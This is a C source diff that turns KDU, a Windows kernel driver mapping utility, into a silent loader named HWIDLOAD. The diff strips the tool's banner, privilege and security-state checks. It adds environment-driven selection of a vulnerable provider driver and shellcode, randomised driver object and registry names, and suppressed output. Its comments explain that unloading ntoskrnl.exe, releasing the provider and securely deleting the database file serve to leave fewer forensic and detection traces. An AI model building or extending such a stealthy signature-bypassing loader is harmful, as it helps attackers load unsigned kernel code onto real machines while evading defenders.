-        RtlGetVersion((PRTL_OSVERSIONINFOW)&osv);
-        if (osv.dwBuildNumber < NT_WIN7_RTM) {
-            supPrintfEvent(kduEventError,
-                "[!] Unsupported WinNT version\r\n");
+        if (NT_SUCCESS(RtlGetVersion((PRTL_OSVERSIONINFOW)&osv)))
+            ntBuildNumber = osv.dwBuildNumber;
+    }
 
-            iResult = ERROR_UNKNOWN_REVISION;
-            break;
-        }
-
-        if (!ntsupUserIsFullAdmin()) {
-            supPrintfEvent(kduEventError, "[!] Administrator privileges are required to continue.\r\n"\
-                "[!] Verify that you have sufficient privileges and you are not running program under any compatibility layer.\r\n");
-            iResult = ERROR_PRIVILEGE_NOT_HELD;
-            break;
-        }
-
-        StringCchPrintfA(szVersion, 100,
-            "[*] Windows version: %u.%u build %u",
-            osv.dwMajorVersion,
-            osv.dwMinorVersion,
-            osv.dwBuildNumber);
-
-        printf_s(T_PRNTDEFAULT, szVersion);
-
-        if (supQuerySecureBootState(&bSecureBoot)) {
-            printf_s("[*] SecureBoot is %sbled on this machine\r\n", bSecureBoot ? "ena" : "disa");
-        }
-
-        //
-        // Providers maybe *not* HVCI compatible.
-        //
-        if (supQueryVBSState(&bVBSRunning, &bHVCIRunning, &bHVCIStrict)) {
-            supPrintfEvent(kduEventInformation, "[*] Virtualization-based security: %s\r\n", bVBSRunning ? "Running" : "Not configured");
-            supPrintfEvent(kduEventInformation, "[*] Hypervisor enforced Code Integrity running: %s\r\n", bHVCIRunning ? "Yes" : "Not configured");
-        }
-
+    hvciEnabled = FALSE;
+    {
         SYSTEM_CODEINTEGRITY_INFORMATION ciPolicy;
         ULONG dummy = 0;
-        BOOL hvciActive = FALSE; 
 
+        RtlSecureZeroMemory(&ciPolicy, sizeof(ciPolicy));
         ciPolicy.Length = sizeof(ciPolicy);
-        ciPolicy.CodeIntegrityOptions = 0;
+
         if (NT_SUCCESS(NtQuerySystemInformation(
             SystemCodeIntegrityInformation,
             &ciPolicy,
             sizeof(ciPolicy),
             &dummy)))
         {
-            if (ciPolicy.CodeIntegrityOptions & CODEINTEGRITY_OPTION_TESTSIGN)
-                printf_s("[*] Test Mode ENABLED\r\n");
-
-            if (ciPolicy.CodeIntegrityOptions & CODEINTEGRITY_OPTION_DEBUGMODE_ENABLED)
-                printf_s("[*] Debug Mode ENABLED\r\n");
-
-            if (ciPolicy.CodeIntegrityOptions & CODEINTEGRITY_OPTION_HVCI_KMCI_ENABLED) {
-                hvciActive = TRUE;
-                printf_s("[*] HVCI KMCI ENABLED\r\n");
-            }
-
-            if (ciPolicy.CodeIntegrityOptions & CODEINTEGRITY_OPTION_WHQL_ENFORCEMENT_ENABLED)
-                printf_s("[*] WHQL enforcement ENABLED\r\n");
-
+            hvciEnabled = (ciPolicy.CodeIntegrityOptions &
+                CODEINTEGRITY_OPTION_HVCI_KMCI_ENABLED) != 0;
         }
-
-        if (osv.dwBuildNumber >= NT_WIN10_REDSTONE5) {
-            BOOL bEnabled = FALSE;
-            if (supDetectMsftBlockList(&bEnabled, FALSE, osv.dwBuildNumber, hvciActive)) {
-                printf_s("[+] MSFT Driver block list is %sbled\r\n", (bEnabled) ? "ena" : "disa");
-            }
-        }
-
-        iResult = KDUProcessCommandLine(bHVCIRunning, osv.dwBuildNumber);
-
-    } while (FALSE);
-
-    FUNCTION_LEAVE_MSG(__FUNCTION__);
-
-    return iResult;
-}
-
-/*
-* KDUIntroBanner
-*
-* Purpose:
-*
-* Display general KDU version info.
-*
-*/
-VOID KDUIntroBanner()
-{
-    IMAGE_NT_HEADERS* ntHeaders = RtlImageNtHeader(NtCurrentPeb()->ImageBaseAddress);
-
-    printf_s("[#] Kernel Driver Utility v%lu.%lu.%lu (build %lu) started, (c)2020 - %lu KDU Project\r\n"\
-        "[#] Built at %s, header checksum 0x%lX\r\n"\
-        "[#] Supported x64 OS : Windows 7 and above\r\n",
-        KDU_VERSION_MAJOR,
-        KDU_VERSION_MINOR,
-        KDU_VERSION_REVISION,
-        KDU_VERSION_BUILD,
-        KDU_COPYRIGHT_YEAR,
-        __TIMESTAMP__,
-        ntHeaders->OptionalHeader.CheckSum);
-}
-
-/*
-* KDUCheckAnotherInstance
-*
-* Purpose:
-*
-* Check if there is another instance running.
-*
-*/
-UINT KDUCheckAnotherInstance()
-{
-    HANDLE mutantHandle;
-    WCHAR szObject[MAX_PATH + 1];
-    WCHAR szName[128];
-
-    OBJECT_ATTRIBUTES obja;
-    UNICODE_STRING usName;
-
-    RtlSecureZeroMemory(szName, sizeof(szName));
-    RtlSecureZeroMemory(szObject, sizeof(szObject));
-
-    supGenerateSharedObjectName(KDU_SYNC_MUTANT, (LPWSTR)&szName);
-
-    StringCchPrintf(szObject,
-        MAX_PATH,
-        L"\\BaseNamedObjects\\%ws",
-        szName);
-
-    RtlInitUnicodeString(&usName, szObject);
-    InitializeObjectAttributes(&obja, &usName, OBJ_CASE_INSENSITIVE, NULL, NULL);
-    NTSTATUS status = NtCreateMutant(&mutantHandle, MUTANT_ALL_ACCESS, &obja, FALSE);
-
-    if (status == STATUS_OBJECT_NAME_COLLISION) {
-        return ERROR_ALREADY_EXISTS;
     }
 
-    return 0;
+    providerId = HwlEnvUlong(L"HWIDLOAD_PROVIDER", KDU_PROVIDER_DEFAULT);
+    shellVersion = HwlEnvUlong(L"HWIDLOAD_SC", KDU_SHELLCODE_V1);
+
+    if (shellVersion < KDU_SHELLCODE_V1 || shellVersion > KDU_SHELLCODE_V4)
+        shellVersion = KDU_SHELLCODE_V1;
+
+    provContext = KDUProviderCreate(providerId,
+        hvciEnabled,
+        ntBuildNumber,
+        shellVersion,
+        ActionTypeMapDriver);
+
+    if (provContext == NULL) {
+        HwlFreeImage(imageBase, imageSize);
+        return 5;
+    }
+
+    if (shellVersion == KDU_SHELLCODE_V3) {
+
+        WCHAR szObjectName[40], szRegistryName[40];
+
+        HwlRandomString(szObjectName, RTL_NUMBER_OF(szObjectName), L"Wf");
+        HwlRandomString(szRegistryName, RTL_NUMBER_OF(szRegistryName), L"Ws");
+
+        if (szObjectName[0]) {
+            ScCreateFixedUnicodeString(&provContext->DriverObjectName, szObjectName);
+            ScCreateFixedUnicodeString(&provContext->DriverRegistryPath, szRegistryName);
+        }
+    }
+
+    bMapped = FALSE;
+
+    //
+    // Always release the provider and wipe the user-mode image, even if the
+    // mapping path raises. A left-loaded provider driver is a much bigger
+    // forensic artifact than a failed map.
+    //
+    __try {
+        bMapped = provContext->Provider->Callbacks.MapDriver(provContext, imageBase);
+    }
+    __finally {
+        KDUProviderRelease(provContext);
+        HwlFreeImage(imageBase, imageSize);
+    }
+
+    return bMapped ? 0 : 6;
+}
+
+/*
+* HwlReleaseNtoskrnl
+*
+* Purpose:
+*
+* Unmap the user mode ntoskrnl.exe image that KDU loads to resolve kernel
+* imports. It is only needed while the shellcode is being built; keeping it
+* mapped leaves a kernel image in this process module list, which is a free
+* flag for anything enumerating loaded modules.
+*
+*/
+static VOID HwlReleaseNtoskrnl()
+{
+    HMODULE hNtos;
+
+    hNtos = GetModuleHandleW(L"ntoskrnl.exe");
+    if (hNtos)
+        LdrUnloadDll(hNtos);
 }
 
 /*
@@ -988,27 +484,34 @@ UINT KDUCheckAnotherInstance()
 */
 int main()
 {
+    INT retVal;
+
+    if (!HwlIsVerbose())
+        HwlSilenceStdio();
+
     HeapSetInformation(NULL, HeapEnableTerminationOnCorruption, NULL, 0);
-    KDUIntroBanner();
 
-    int retVal = KDUCheckAnotherInstance();
-
-    if (retVal != ERROR_ALREADY_EXISTS) {
-
-        __try {
-            retVal = KDUMain();
-        }
-        __except (EXCEPTION_EXECUTE_HANDLER) {
-            printf_s("[!] Unhandled exception 0x%lx\r\n", GetExceptionCode());
-            return -1;
-        }
-
+    __try {
+        retVal = HwlMapDriver();
     }
-    else {
-        supPrintfEvent(kduEventError,
-            "[!] Another instance is running, close it before\r\n");
+    __except (EXCEPTION_EXECUTE_HANDLER) {
+        retVal = -1;
     }
 
-    printf_s("[+] Return value: %d. Bye-bye!\r\n", retVal);
+    KDUProviderUnloadDB();
+    HwlReleaseNtoskrnl();
+
+    {
+        WCHAR szDbPath[MAX_PATH * 2];
+        DWORD cchDbPath;
+
+        cchDbPath = GetEnvironmentVariableW(L"HWIDLOAD_DB",
+            szDbPath,
+            RTL_NUMBER_OF(szDbPath));
+
+        if (cchDbPath > 0 && cchDbPath < RTL_NUMBER_OF(szDbPath))
+            supSecurelyDeleteFile(szDbPath);
+    }
+
     return retVal;
 }
